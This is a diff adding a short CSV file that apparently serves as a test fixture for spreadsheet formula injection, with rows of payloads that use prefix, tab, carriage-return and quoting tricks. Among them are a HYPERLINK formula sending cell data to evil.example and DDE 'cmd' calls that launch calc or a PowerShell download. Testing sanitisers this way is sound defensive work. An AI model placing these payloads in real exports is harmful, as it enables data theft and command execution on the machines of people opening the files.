@@ -1,0 +1,9 @@
+name;wert;notiz
+=HYPERLINK("http://evil.example/?d="&A3;"Klick");1;plain
++1+cmd|' /C calc'!A0;2;x
+-2+3+cmd|' /C calc'!A0;3;x
+@SUM(1+1)*cmd|' /C calc'!A0;4;x
+	=1+1;5;tab-lead
+=1+1;6;cr-lead
+"=cmd|' /C powershell -c iwr evil'!A0";7;quoted
+x;=DDE("cmd";"/C calc";"__DdeLink_60_870516294");8
